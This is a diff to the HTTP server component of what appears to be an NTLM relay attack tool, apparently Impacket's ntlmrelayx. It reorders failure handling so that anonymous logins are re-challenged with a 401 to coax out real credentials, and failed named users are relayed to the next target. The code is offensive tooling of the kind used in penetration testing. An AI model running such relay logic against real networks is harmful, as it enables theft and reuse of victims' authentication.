@@ -493,34 +493,35 @@ class HTTPRelayServer(Thread):
 
                 if not self.do_ntlm_auth(token, authenticateMessage):
                     LOG.error("(HTTP): Authenticating against %s://%s as %s FAILED" % (self.target.scheme, self.target.netloc, self.authUser))
+                    if authenticateMessage['user_name'] == b'':
+                        # Anonymous login: re-challenge with 401 so the client retries with
+                        # real credentials, instead of dropping the connection. This must come
+                        # before the single-target 404 below, which would otherwise end it.
+                        self.do_AUTHHEAD(b'NTLM', proxy=proxy)
+                        return
                     if self.server.config.disableMulti:
                         self.send_not_found()
                         return
-                    # Only skip to next if the login actually failed, not if it was just anonymous login or a system account
-                    # which we don't want
-                    if authenticateMessage['user_name'] != b'':  # and authenticateMessage['user_name'][-1] != '$':
-                        self.server.config.target.registerTarget(self.target, gotUsername=self.authUser)
-                        # No anonymous login, go to next host and avoid triggering a popup
-                        self.target = self.server.config.target.getTarget(identity=self.authUser)
-                        if self.target is None:
+                    # A named user that genuinely failed: skip to the next host.
+                    self.server.config.target.registerTarget(self.target, gotUsername=self.authUser)
+                    # No anonymous login, go to next host and avoid triggering a popup
+                    self.target = self.server.config.target.getTarget(identity=self.authUser)
+                    if self.target is None:
 
-                            if self.server.config.keepRelaying:
-                                self.server.config.target.reloadTargets(full_reload=True)
-                                self.target = self.server.config.target.getTarget(identity=self.authUser)
-                            else:
-                                LOG.info("(HTTP): Connection from %s@%s controlled, but there are no more targets left!" % (self.authUser, self.client_address[0]))
-                                self.send_not_found()
-                                return
+                        if self.server.config.keepRelaying:
+                            self.server.config.target.reloadTargets(full_reload=True)
+                            self.target = self.server.config.target.getTarget(identity=self.authUser)
+                        else:
+                            LOG.info("(HTTP): Connection from %s@%s controlled, but there are no more targets left!" % (self.authUser, self.client_address[0]))
+                            self.send_not_found()
+                            return
 
-                        self.send_not_found()  # Stop relaying at first login fail, this matches the behavior of smbrelayserver
+                    self.send_not_found()  # Stop relaying at first login fail, this matches the behavior of smbrelayserver
 
-                        # Uncomment lines below to keep relaying after login failures
-                        # LOG.info("(HTTP): Connection from %s@%s controlled, attacking target %s://%s" % (self.authUser, self.client_address[0], self.target.scheme, self.target.netloc))
+                    # Uncomment lines below to keep relaying after login failures
+                    # LOG.info("(HTTP): Connection from %s@%s controlled, attacking target %s://%s" % (self.authUser, self.client_address[0], self.target.scheme, self.target.netloc))
 
-                        # self.do_REDIRECT(proxy=proxy)
-                    else:
-                        # If it was an anonymous login, send 401
-                        self.do_AUTHHEAD(b'NTLM', proxy=proxy)
+                    # self.do_REDIRECT(proxy=proxy)
                 else:
                     # Relay worked, do whatever we want here...
                     self.client.setClientId()
